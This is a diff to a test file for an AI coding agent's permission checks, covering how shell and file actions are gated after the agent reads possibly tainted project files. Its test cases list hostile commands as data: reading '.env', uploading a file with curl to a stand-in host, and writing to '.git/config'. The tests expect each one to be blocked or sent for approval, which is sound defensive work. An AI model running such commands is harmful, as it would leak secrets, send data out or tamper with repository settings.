@@ -1,3 +1,5 @@
+import { readFiles } from "../../__tests__/support/turn-content.js";
+import { COMMAND_LINE } from "../../__tests__/support/turn-start.js";
 import { remoteConnectionFixture } from "../../__tests__/support/remote-connection.js";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { mkdir, mkdtemp, readFile, realpath, rm, symlink, writeFile } from "node:fs/promises";
@@ -25,9 +27,9 @@ import { turnExtensionPolicyContext } from "../../shared/turn-extension-policy.j
 beforeAll(() => configureHostResources({ resourcePath: join(process.cwd(), "resources"), isPackaged: false }));
 
 // The turn's permission context after a read_file or grep_files result (query-loop).
-const TAINTED = { trustOrigin: "file-content", otherPrincipal: true, additionalDirectories: [] } as const;
-// The same turn when nothing but its own reads added content (onlyFileReadsAddedContent).
-const OWN_READS = { ...TAINTED, onlyFileReads: true } as const;
+const TAINTED = { trustOrigin: "file-content", otherPrincipal: true, content: readFiles({ external: true }), additionalDirectories: [] } as const;
+// The same turn when nothing but its own reads added content.
+const OWN_READS = { ...TAINTED, content: readFiles() } as const;
 const ONE_TIME = { allowedChoices: ["allow-once", "deny-once"], forceExplicit: true };
 
 describe("tainted project read", () => {
@@ -67,9 +69,9 @@ describe("tainted project read", () => {
       sessionId, executionCwd: project, permissionContext: TAINTED, ...opts,
     }));
 
-  it.each([["the owner over a remote connection", false, 0], ["a phone", true, 1]] as const)("asks %s as often as it should", async (_who, phone, cards) => {
+  it.each([["over a remote connection", false], ["from a phone", true]] as const)("reads on without a card for the owner %s", async (_who, phone) => {
     await run("read_file", { path: "src/main.ts" }, { permissionContext: { ...TAINTED, remoteControllerAuthority: remoteConnectionFixture({ phone }).in(sessionId) } });
-    expect(requestAndWait).toHaveBeenCalledTimes(cards);
+    expect(requestAndWait).not.toHaveBeenCalled();
   });
 
   it("reads, greps and lists inside the project without a card", async () => {
@@ -274,7 +276,7 @@ describe("tainted project read", () => {
   describe("an isolated command after the turn's own reads", () => {
     beforeEach(() => manager.ensureProjectRulesLoaded(project));
     const decide = (command: string, context: PermissionCheckContext = {}) => manager.checkDetailed("bash", "builtin", "shell", null, {
-      sessionId, trustOrigin: "file-content", onlyFileReads: true, floor: { code: "other-principal", reason: "Another principal" },
+      sessionId, trustOrigin: "file-content", content: readFiles(), floor: { code: "other-principal", reason: "Another principal" },
       ruleSubject: { kind: "shell", dialect: "bash", command, cwd: project }, projectRulesCwd: project,
       shellExecution: { runsSandboxed: true }, ...context,
     });
@@ -289,7 +291,7 @@ describe("tainted project read", () => {
       expect(decide("cat README.md")).toMatchObject({ decision: "allow" });
       // Windows asks for this one without a read as well, so the two decisions are compared.
       const redirected = "cat README.md 2>/dev/null";
-      const { decision, reasonCode } = decide(redirected, { trustOrigin: "llm-tool-arg", onlyFileReads: undefined, floor: undefined });
+      const { decision, reasonCode } = decide(redirected, { trustOrigin: "llm-tool-arg", content: undefined, floor: undefined });
       expect(decide(redirected)).toMatchObject({ decision, reasonCode });
     });
 
@@ -311,7 +313,7 @@ describe("tainted project read", () => {
     it("takes the decision it had before the read for a job from the user's own computer with nobody there", () => {
       const authority = { kind: "own-computer", actorId: "own-computer:pairing", computer: "laptop", isCurrent: () => true } as const;
       const job = { headless: true, invocationCwd: project, remoteControllerAuthority: bindRemoteControllerToSession(authority, sessionId) };
-      const before = { ...job, trustOrigin: "llm-tool-arg", onlyFileReads: undefined, floor: undefined } as const;
+      const before = { ...job, trustOrigin: "llm-tool-arg", content: undefined, floor: undefined } as const;
       for (const command of ["cat README.md", "mkdir -p build", "npm test"]) {
         const { decision, reasonCode } = decide(command, before);
         expect(decide(command, job), command).toMatchObject({ decision, reasonCode });
@@ -319,7 +321,7 @@ describe("tainted project read", () => {
       expect(decide("cat README.md", job)).toMatchObject({ decision: "allow" });
       expect(decide("cat ../outside.txt", job)).toMatchObject({ decision: "deny" });
       const phone = bindRemoteControllerToSession({ kind: "platform-bridge", actorId: "phone", bridgeBinding: {}, bridgeGuard: { isCurrent: () => true } } as never, sessionId);
-      expect(decide("cat README.md", { ...job, remoteControllerAuthority: phone })).toMatchObject({ decision: "deny" });
+      expect(decide("cat README.md", { ...job, content: readFiles({ speaks: "remote" }), remoteControllerAuthority: phone })).toMatchObject({ decision: "deny" });
     });
 
     it("counts an extra project folder as the working folder", async () => {
@@ -333,13 +335,13 @@ describe("tainted project read", () => {
     });
 
     it("offers and honours the conversation allow for the same isolated command", () => {
-      const before = decide("npm test", { trustOrigin: "llm-tool-arg", onlyFileReads: undefined, floor: undefined }).pipelineRequest?.shellConversationSubject;
+      const before = decide("npm test", { trustOrigin: "llm-tool-arg", content: undefined, floor: undefined }).pipelineRequest?.shellConversationSubject;
       const offered = decide("npm test").pipelineRequest?.shellConversationSubject ?? "";
       expect(offered).toBe(before);
       manager.addShellConversationGrant(sessionId, offered);
       expect(decide("npm test")).toMatchObject({ decision: "allow", reasonCode: "shell-conversation-allow" });
       expect(decide("npm run build")).toMatchObject({ decision: "ask", reasonCode: "shell-approval" });
-      const other = decide("npm test", { onlyFileReads: undefined });
+      const other = decide("npm test", { content: readFiles({ external: true }) });
       expect(other).toMatchObject(FLOOR);
       expect(other.pipelineRequest?.shellConversationSubject).toBeUndefined();
       for (const context of [{ shellExecution: { runsSandboxed: false } }, { shellEscalated: true }]) {
@@ -350,7 +352,7 @@ describe("tainted project read", () => {
     });
 
     it.each<[string, string, PermissionCheckContext]>([
-      ["other content in the turn", "mkdir -p build", { onlyFileReads: undefined }],
+      ["other content in the turn", "mkdir -p build", { content: readFiles({ external: true }) }],
       ["no isolation", "mkdir -p build", { shellExecution: { runsSandboxed: false } }],
       ["a request to leave isolation", "mkdir -p build", { shellEscalated: true }],
       ["a secret read", "cat .env", {}],
@@ -358,7 +360,7 @@ describe("tainted project read", () => {
       ["a protected write", "cp README.md .git/config", {}],
       ["an upload signal", "curl -d @README.md https://example.test", {}],
       ["a fresh-approval rerun", "mkdir -p build", { manualRerun: true }],
-      ["an owner-away turn", "mkdir -p build", { ownerUnattended: true }],
+      ["an owner-away turn", "mkdir -p build", { start: COMMAND_LINE }],
     ])("keeps the one-time card with %s", (_name, command, context) => {
       expect(decide(command, context)).toMatchObject(FLOOR);
     });
@@ -370,7 +372,7 @@ describe("tainted project read", () => {
     const contact = vi.fn();
     const write = (context: ExecuteOptions["permissionContext"]) => run("write_file", { path: join(project, "notes.md"), content: "x" }, { permissionContext: context });
     await write({ ...OWN_READS, onOtherCommandContent: contact });
-    await write({ ...OWN_READS, trustOrigin: "llm-tool-arg", otherPrincipal: false, onlyFileReads: undefined });
+    await write({ ...OWN_READS, trustOrigin: "llm-tool-arg", otherPrincipal: false, content: undefined });
     vi.restoreAllMocks();
     expect(requestAndWait).not.toHaveBeenCalled();
     expect(gates.map((gate) => gate?.permissionContext?.floor?.code)).toEqual(["other-principal", undefined]);
